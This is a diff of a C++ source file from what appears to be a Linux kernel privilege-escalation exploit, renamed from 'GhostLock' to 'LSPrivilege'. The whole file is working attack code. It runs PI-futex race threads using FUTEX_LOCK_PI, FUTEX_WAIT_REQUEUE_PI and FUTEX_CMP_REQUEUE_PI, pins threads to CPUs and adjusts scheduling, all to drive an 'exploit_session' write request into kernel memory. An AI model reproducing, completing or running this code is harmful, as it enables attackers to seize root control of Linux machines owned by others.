@@ -1,5 +1,5 @@
 /*
- * GhostLock — PI race worker threads and the per-write route entry.
+ * LSPrivilege — PI race worker threads and the per-write route entry.
  *
  * Split out of main.cpp; the statement order and log text are unchanged.
  */
@@ -7,21 +7,27 @@
 #include "race/threads.hpp"
 
 #include "attack/ops.hpp"
+#include "kernelsnitch/utils.h"
 #include "profile/model.h"
+#include "race/failure.hpp"
+#include "race/thread_ops.hpp"
 #include "route/route_controller.h"
 #include "route/route_policy.hpp"
 #include "session/exploit_session.hpp"
 
-using namespace ghostlock;
+#include <linux/futex.h>
+#include <sys/syscall.h>
 
-namespace ghostlock::race {
+using namespace lsprivilege;
+
+namespace lsprivilege::race {
     void *waiter_thread(void *arg) {
         auto *race = static_cast<PiRace *>(arg);
         const memory::WriteRequest *request = race->request;
-        support::disable_rseq_for_thread();
+        disable_rseq_for_thread();
         int32_t tid = static_cast<int32_t>(syscall(SYS_gettid));
         race->waiter_tid.store(tid);
-        if (support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0) != 0)
+        if (futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0) != 0)
             pr_error("waiter lock chain errno=%d\n", errno);
         race->waiter_ready.store(1);
         while (!race->owner_started.load())
@@ -45,7 +51,7 @@ namespace ghostlock::race {
             }
         }
         race->waiter_waiting.store(1);
-        support::futex_op(&race->wait_futex, FUTEX_WAIT_REQUEUE_PI, 0, &timeout,
+        futex_op(&race->wait_futex, FUTEX_WAIT_REQUEUE_PI, 0, &timeout,
                           &race->target_futex, 0);
         route::RouteController controller;
         controller.init(race, &session::g_exploit_session.profile);
@@ -62,11 +68,11 @@ namespace ghostlock::race {
             uint32_t dummy_pi = 0x80000000U | static_cast<uint32_t>(getpid());
             struct timespec expired = {.tv_sec = 0, .tv_nsec = 0};
             errno = 0;
-            long disarm = support::futex_op(&dummy_pi, FUTEX_LOCK_PI, 0, &expired, nullptr, 0);
+            long disarm = futex_op(&dummy_pi, FUTEX_LOCK_PI, 0, &expired, nullptr, 0);
             pr_info("mcast ghost disarm ret=%ld errno=%d\n", disarm, errno);
         }
         race->route_done.store(1);
-        support::futex_op(&race->chain_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
+        futex_op(&race->chain_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
         while (!race->owner_chain_done.load())
             usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
         return nullptr;
@@ -74,8 +80,8 @@ namespace ghostlock::race {
 
     void *owner_thread(void *arg) {
         auto *race = static_cast<PiRace *>(arg);
-        support::disable_rseq_for_thread();
-        long lock_target = support::futex_op(
+        disable_rseq_for_thread();
+        long lock_target = futex_op(
             &race->target_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
         if (lock_target != 0) pr_error("owner lock target errno=%d\n", errno);
         while (!race->waiter_ready.load() &&
@@ -83,21 +89,21 @@ namespace ghostlock::race {
             usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
         if (race->owner_stop.load()) {
             if (lock_target == 0)
-                support::futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
+                futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
             return nullptr;
         }
         race->owner_started.store(1);
-        support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
+        futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
         race->owner_chain_done.store(1);
         while (!race->owner_stop.load()) sleep(1);
         if (lock_target == 0)
-            support::futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
+            futex_op(&race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
         return nullptr;
     }
 
     void *consumer_thread(void *arg) {
         auto *race = static_cast<PiRace *>(arg);
-        support::disable_rseq_for_thread();
+        disable_rseq_for_thread();
         kernel::pin_to_core(static_cast<size_t>(race->consumer_cpu));
         pr_info("consumer thread running on cpu=%d\n", sched_getcpu());
         int32_t seen = 0;
@@ -131,13 +137,13 @@ namespace ghostlock::race {
                     int32_t consumer_nice = session::g_exploit_session.profile.has_compact_waiter()
                                             ? (calls_this_seq % 19) + 1
                                             : kernel::PSELECT_CONSUMER_NICE;
-                    long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
+                    long sched_ret = sched_setattr_tid(tid, consumer_nice);
                     if (sched_ret != 0) {
                         struct timespec ft = {.tv_sec = 0, .tv_nsec = 50000000};
-                        long fret = support::futex_op(
+                        long fret = futex_op(
                             &race->target_futex, FUTEX_LOCK_PI, 0, &ft, nullptr, 0);
                         if (fret == 0) {
-                            support::futex_op(
+                            futex_op(
                                 &race->target_futex, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0);
                             sched_ret = 0;
                         }
@@ -162,16 +168,16 @@ namespace ghostlock::race {
             fast_repair ? 5000 : session::g_exploit_session.profile.select_enter_delay_us(),
             config::runtime_config_snapshot().main_cpu,
             config::runtime_config_snapshot().consumer_cpu)) {
-            support::fail_stop_dirty_race("reset with live PI workers", EBUSY);
+            fail_stop_dirty_race("reset with live PI workers", EBUSY);
         }
         session::g_exploit_session.race.fast_repair.store(fast_repair);
     }
-} // namespace ghostlock::race
+} // namespace lsprivilege::race
 
 /* Wait for the parked waiter/owner pair, trigger the PI requeue and return the
  * route outcome once the waiter reported completion. The count/timeout policy
  * lives in outcome_with_counters() and TODO(pi-timeout-01). */
-ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
+lsprivilege::route::RouteStatus lsprivilege::race::PiRace::run() noexcept {
     while (!waiter_waiting.load() || !owner_started.load())
         usleep(session::g_exploit_session.profile.race_state_poll_interval_us());
     pr_info("[route] waiter parked; owner started\n");
@@ -179,7 +185,7 @@ ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
                ? 5000
                : session::g_exploit_session.profile.race_setup_settle_us());
     errno = 0;
-    long rq = support::futex_op(&wait_futex, FUTEX_CMP_REQUEUE_PI, 1,
+    long rq = futex_op(&wait_futex, FUTEX_CMP_REQUEUE_PI, 1,
                                 reinterpret_cast<void *>(1),
                                 &target_futex, 0);
     pr_info("[route] CMP_REQUEUE_PI ret=%ld errno=%d; waiting route_done\n",
@@ -213,7 +219,7 @@ ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
     return outcome_with_counters(status, calls, success);
 }
 
-namespace ghostlock::race {
+namespace lsprivilege::race {
     /* Create, synchronize, stop and join one explicitly owned PI race. */
     Status run_main_route_threads(const memory::WriteRequest &request) {
         reset_main_route_state();
@@ -223,7 +229,7 @@ namespace ghostlock::race {
         if (error) {
             if (session::g_exploit_session.race.route_status.code ==
                 route::ROUTE_DIRTY_FAILURE) {
-                support::fail_stop_dirty_race(
+                fail_stop_dirty_race(
                     "partial PI worker startup cleanup", error);
             }
             session::g_exploit_session.race.route_status = route::RouteStatus{
@@ -236,14 +242,14 @@ namespace ghostlock::race {
         }
         route::RouteStatus status = session::g_exploit_session.race.run();
         if (status.code == route::ROUTE_DIRTY_FAILURE) {
-            support::fail_stop_dirty_race("route_done deadline", status.error_number);
+            fail_stop_dirty_race("route_done deadline", status.error_number);
         }
         session::g_exploit_session.race.request_stop();
         const int32_t join_error = session::g_exploit_session.race.join();
         if (join_error != 0) {
-            support::fail_stop_dirty_race("PI worker join", join_error);
+            fail_stop_dirty_race("PI worker join", join_error);
         }
         pr_info("[route] threads joined\n");
         return status.code == route::ROUTE_OK;
     }
-} // namespace ghostlock::race
+} // namespace lsprivilege::race
